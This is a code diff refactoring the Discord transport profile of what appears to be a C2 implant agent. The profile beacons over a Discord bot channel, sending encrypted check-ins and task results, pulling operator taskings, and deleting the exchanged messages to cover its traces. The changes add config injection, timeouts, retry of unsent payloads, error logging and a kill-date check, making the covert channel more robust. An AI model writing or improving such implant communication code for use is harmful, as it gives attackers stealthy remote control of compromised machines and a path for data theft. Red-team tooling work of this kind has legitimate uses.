@@ -23,21 +23,33 @@ namespace Agent.Profiles
         private readonly HttpClient _httpClient;
         private CheckinResponse cir;
 
+        private const int IDLE_POLL_MS = 100;
+        private const int CHECKIN_TIMEOUT_MS = 60000;
+        private const int DISCORD_MAX_MESSAGE_LENGTH = 1950;
         private bool checkedin = false;
         private bool connected = false;
         private int currentAttempt = 0;
         private int maxAttempts = 10;
+        private string? pendingPayload;
 
         public event EventHandler<TaskingReceivedArgs> SetTaskingReceived;
 
         private CancellationTokenSource cancellationTokenSource { get; set; } = new CancellationTokenSource();
         public DiscordProfile(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager)
+            : this(config, crypto, logger, messageManager, DiscordProfileConfig.Default)
         {
+        }
+
+        internal DiscordProfile(IAgentConfig config, ICryptoManager crypto, ILogger logger, IMessageManager messageManager, DiscordProfileConfig profileConfig)
+        {
+            ArgumentNullException.ThrowIfNull(profileConfig);
+
             crypt = crypto;
             agentConfig = config;
+            this.logger = logger;
             this.messageManager = messageManager;
-            _token = "discord_token";
-            _channel_id = ulong.Parse("bot_channel");
+            _token = profileConfig.Token;
+            _channel_id = profileConfig.ChannelId;
 
             var gateway_config = new DiscordSocketConfig()
             {
@@ -49,15 +61,11 @@ namespace Agent.Profiles
             _client.Ready += _client_Ready;
         }
 
-        private async Task _client_Ready()
+        private Task _client_Ready()
         {
-            _channel = (ITextChannel)_client.GetChannel(_channel_id);
-
-            if (_channel is null)
-            {
-                Environment.Exit(0);
-            }
+            _channel = _client.GetChannel(_channel_id) as ITextChannel;
             clientReady.Set();
+            return Task.CompletedTask;
         }
 
         private async Task _client_MessageReceived(SocketMessage message)
@@ -67,91 +75,143 @@ namespace Agent.Profiles
                 return;
             }
 
-
-            MessageWrapper discordMessage;
-            if (message.Attachments.Count > 0 && message.Attachments.FirstOrDefault().Filename.Contains(_uuid))
+            try
             {
-                discordMessage = JsonConvert.DeserializeObject<MessageWrapper>(await GetFileContentsAsync(message.Attachments.FirstOrDefault().Url));
-            }
-            else
-            {
-                discordMessage = JsonConvert.DeserializeObject<MessageWrapper>(message.Content);
-            }
-
-            if (discordMessage is not null & !discordMessage.to_server && discordMessage.client_id == _uuid) //It belongs to us
-            {
-                try
+                MessageWrapper? discordMessage = null;
+                var firstAttachment = message.Attachments.FirstOrDefault();
+                if (firstAttachment is not null && firstAttachment.Filename.Contains(_uuid))
                 {
-                    _ = message.DeleteAsync();
+                    string fileContents = await GetFileContentsAsync(firstAttachment.Url);
+                    if (!string.IsNullOrEmpty(fileContents))
+                    {
+                        discordMessage = JsonConvert.DeserializeObject<MessageWrapper>(fileContents);
+                    }
                 }
-                catch { }
-
-                if (!checkedin)
+                else if (!string.IsNullOrEmpty(message.Content))
                 {
-                    cir = System.Text.Json.JsonSerializer.Deserialize(this.crypt.Decrypt(discordMessage.message), CheckinResponseJsonContext.Default.CheckinResponse);
-                    checkinAvailable.Set();
-                    return;
+                    discordMessage = JsonConvert.DeserializeObject<MessageWrapper>(message.Content);
                 }
 
-                //If we make it to here, it's a tasking response
-                GetTaskingResponse gtr = System.Text.Json.JsonSerializer.Deserialize(this.crypt.Decrypt(discordMessage.message), GetTaskingResponseJsonContext.Default.GetTaskingResponse);
-                if (gtr == null)
+                if (discordMessage is not null && !discordMessage.to_server && discordMessage.client_id == _uuid)
                 {
-                    return;
+                    _ = message.DeleteAsync().ContinueWith(_ => { }, TaskScheduler.Default);
+
+                    string decrypted = this.crypt.Decrypt(discordMessage.message);
+                    if (string.IsNullOrEmpty(decrypted))
+                    {
+                        return;
+                    }
+
+                    if (!checkedin)
+                    {
+                        cir = System.Text.Json.JsonSerializer.Deserialize(decrypted, CheckinResponseJsonContext.Default.CheckinResponse);
+                        checkinAvailable.Set();
+                        return;
+                    }
+
+                    GetTaskingResponse? gtr = System.Text.Json.JsonSerializer.Deserialize(decrypted, GetTaskingResponseJsonContext.Default.GetTaskingResponse);
+                    if (gtr == null)
+                    {
+                        return;
+                    }
+
+                    TaskingReceivedArgs tra = new TaskingReceivedArgs(gtr);
+                    this.SetTaskingReceived?.Invoke(this, tra);
                 }
-
-                TaskingReceivedArgs tra = new TaskingReceivedArgs(gtr);
-                this.SetTaskingReceived(this, tra);
             }
-
+            catch (Exception e)
+            {
+                this.logger?.Debug($"[discord] MessageReceived error: {e.Message}");
+            }
         }
 
         private async Task<bool> Start()
         {
-            await _client.StartAsync();
-            await _client.LoginAsync(TokenType.Bot, _token);
-            clientReady.WaitOne();
-            return _client.LoginState == LoginState.LoggedIn;
+            try
+            {
+                await _client.StartAsync();
+                await _client.LoginAsync(TokenType.Bot, _token);
+                clientReady.WaitOne(TimeSpan.FromSeconds(30));
+                return _client.LoginState == LoginState.LoggedIn;
+            }
+            catch (Exception e)
+            {
+                this.logger?.Debug($"[discord] Start error: {e.Message}");
+                return false;
+            }
         }
 
         public async Task<CheckinResponse> Checkin(Checkin checkin)
         {
-            //Write our checkin message to the pipe
+            bool sent = await this.Send(System.Text.Json.JsonSerializer.Serialize(checkin, CheckinJsonContext.Default.Checkin));
+            if (!sent)
+            {
+                return new CheckinResponse() { status = "failed" };
+            }
 
-            await this.Send(System.Text.Json.JsonSerializer.Serialize(checkin, CheckinJsonContext.Default.Checkin));
+            try
+            {
+                if (!checkinAvailable.Wait(CHECKIN_TIMEOUT_MS, cancellationTokenSource.Token) || this.cir is null)
+                {
+                    return new CheckinResponse() { status = "failed" };
+                }
+            }
+            catch (OperationCanceledException)
+            {
+                return new CheckinResponse() { status = "failed" };
+            }
 
-            //Wait for a checkin response message
-            checkinAvailable.Wait();
-
-            //We got a checkin response, so let's finish the checkin process
             this.checkedin = true;
-
             return this.cir;
         }
 
         public async Task StartBeacon()
         {
-            //Main beacon loop handled here
+            this.cancellationTokenSource?.Dispose();
             this.cancellationTokenSource = new CancellationTokenSource();
             while (!cancellationTokenSource.Token.IsCancellationRequested)
             {
+                if (this.agentConfig.killDate <= DateTime.Now)
+                {
+                    this.StopBeacon();
+                    break;
+                }
+
                 if (_client.LoginState != LoginState.LoggedIn)
                 {
                     await this.Start();
                 }
 
-                //Check if we have something to send.
-                if (!this.messageManager.HasResponses())
+                if (this.pendingPayload is null && !this.messageManager.HasResponses())
                 {
+                    try
+                    {
+                        await Task.Delay(IDLE_POLL_MS, cancellationTokenSource.Token);
+                    }
+                    catch (OperationCanceledException)
+                    {
+                        break;
+                    }
                     continue;
                 }
 
                 try
                 {
-                    await this.Send(messageManager.GetAgentResponseString());
+                    string payload = this.pendingPayload ?? messageManager.GetAgentResponseString();
+                    this.pendingPayload = payload;
+                    if (await this.Send(payload))
+                    {
+                        this.pendingPayload = null;
+                        this.currentAttempt = 0;
+                    }
+                    else
+                    {
+                        this.currentAttempt++;
+                    }
                 }
                 catch (Exception e)
                 {
+                    this.logger?.Debug($"[discord] Beacon error: {e.Message}");
                     this.currentAttempt++;
                 }
 
@@ -161,14 +221,22 @@ namespace Agent.Profiles
                 }
             }
         }
-        internal async Task<string> Send(string json)
+        internal async Task<bool> Send(string json)
         {
             if (_client.LoginState != LoginState.LoggedIn)
             {
-                await this.Start();
+                if (!await this.Start())
+                {
+                    return false;
+                }
             }
 
             string msg = this.crypt.Encrypt(json);
+            if (string.IsNullOrEmpty(msg))
+            {
+                return false;
+            }
+
             MessageWrapper discordMessage = new MessageWrapper()
             {
                 to_server = true,
@@ -179,30 +247,43 @@ namespace Agent.Profiles
 
             if (_channel is null)
             {
-                _channel = (ITextChannel)_client.GetChannel(_channel_id);
+                _channel = _client.GetChannel(_channel_id) as ITextChannel;
+                if (_channel is null)
+                {
+                    return false;
+                }
             }
 
-            if (json.Length > 1950)
+            string serialized = System.Text.Json.JsonSerializer.Serialize(discordMessage);
+            if (serialized.Length > DISCORD_MAX_MESSAGE_LENGTH)
             {
-                using (MemoryStream stream = new MemoryStream(System.Text.Encoding.ASCII.GetBytes(System.Text.Json.JsonSerializer.Serialize(discordMessage))))
+                using (MemoryStream stream = new MemoryStream(System.Text.Encoding.UTF8.GetBytes(serialized)))
                 {
                     try
                     {
-                        await _channel.SendFileAsync(stream, discordMessage.client_id + ".server");
+                        await _channel.SendFileAsync(stream, _uuid + ".server");
+                        return true;
                     }
-                    catch { }
+                    catch (Exception e)
+                    {
+                        this.logger?.Debug($"[discord] SendFile error: {e.Message}");
+                        return false;
+                    }
                 }
             }
             else
             {
                 try
                 {
-                    await _channel.SendMessageAsync(System.Text.Json.JsonSerializer.Serialize(discordMessage));
+                    await _channel.SendMessageAsync(serialized);
+                    return true;
                 }
-                catch { }
+                catch (Exception e)
+                {
+                    this.logger?.Debug($"[discord] SendMessage error: {e.Message}");
+                    return false;
+                }
             }
-
-            return String.Empty;
         }
 
         public bool StopBeacon()
